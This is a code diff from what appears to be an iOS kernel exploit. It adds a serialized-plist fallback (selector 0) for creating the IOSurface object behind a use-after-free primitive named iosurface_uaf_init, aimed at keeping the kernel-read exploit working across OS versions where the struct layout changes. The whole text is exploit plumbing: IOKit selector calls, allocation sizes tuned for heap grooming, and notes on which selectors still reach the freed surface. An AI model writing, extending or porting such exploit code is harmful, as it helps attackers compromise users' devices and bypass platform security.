@@ -124,11 +124,49 @@ static uint32_t iosurface_create_fast(io_connect_t connect, uint32_t alloc_size)
                                            NULL, NULL,
                                            output, &output_cnt);
     if (kr != KERN_SUCCESS) {
-        KREAD_LOG("create_surface failed: 0x%x", kr);
+        KREAD_LOG("create_surface (sel 6) failed: 0x%x", kr);
         return 0;
     }
 
     uint32_t surface_id = *(uint32_t *)(output + 0x18);
+    return surface_id;
+}
+
+// Create surface via full serialized path (selector 0) — XML plist input.
+// Works when the fast path struct format has changed (iOS 27+).
+static uint32_t iosurface_create_serialized(io_connect_t connect, uint32_t alloc_size)
+{
+    NSDictionary *props = @{
+        @"IOSurfaceAllocSize":      @(alloc_size),
+        @"IOSurfaceWidth":          @(64),
+        @"IOSurfaceHeight":         @(64),
+        @"IOSurfaceBytesPerElement": @(4),
+        @"IOSurfaceBytesPerRow":    @(256),
+        @"IOSurfacePixelFormat":    @(0x42475241), // 'BGRA'
+    };
+    NSData *plist = [NSPropertyListSerialization dataWithPropertyList:props
+                     format:NSPropertyListXMLFormat_v1_0 options:0 error:nil];
+    if (!plist) {
+        KREAD_LOG("create_serialized: plist serialization failed");
+        return 0;
+    }
+
+    char output[IOSURFACE_LOCK_RESULT_SIZE];
+    memset(output, 0, sizeof(output));
+    size_t output_cnt = sizeof(output);
+
+    kern_return_t kr = IOConnectCallMethod(connect, 0,
+                                           NULL, 0,
+                                           plist.bytes, plist.length,
+                                           NULL, NULL,
+                                           output, &output_cnt);
+    if (kr != KERN_SUCCESS) {
+        KREAD_LOG("create_serialized (sel 0) failed: 0x%x", kr);
+        return 0;
+    }
+
+    uint32_t surface_id = *(uint32_t *)(output + 0x18);
+    KREAD_LOG("create_serialized: surface_id=0x%x (output_cnt=%zu)", surface_id, output_cnt);
     return surface_id;
 }
 
@@ -417,13 +455,20 @@ int iosurface_uaf_init(void)
     // Try fast path first (raw struct, works on iOS 15-18)
     g_uaf_surface_id = iosurface_create_fast(g_iosurface_connect, 0x4000);
     if (!g_uaf_surface_id) {
-        KREAD_LOG("Fast path failed, retrying with smaller alloc");
+        KREAD_LOG("Fast path (0x4000) failed, trying smaller");
         g_uaf_surface_id = iosurface_create_fast(g_iosurface_connect, 0x100);
     }
 
-    // Framework API fallback (CFDictionary serialized to plist — survives ABI changes)
+    // Serialized path (selector 0, XML plist) — same connection, survives struct changes
     if (!g_uaf_surface_id) {
-        KREAD_LOG("Fast path unavailable, using IOSurfaceCreate framework API");
+        KREAD_LOG("Fast path unavailable, trying serialized create (sel 0)");
+        g_uaf_surface_id = iosurface_create_serialized(g_iosurface_connect, 0x4000);
+    }
+
+    // Framework API last resort — creates on a DIFFERENT internal connection,
+    // but the surface_id is global so sel 16/17/2/3 still work via g_iosurface_connect
+    if (!g_uaf_surface_id) {
+        KREAD_LOG("Serialized path failed, trying IOSurfaceCreate framework API");
         NSDictionary *props = @{
             @"IOSurfaceAllocSize":  @(0x4000),
             @"IOSurfaceWidth":      @(64),
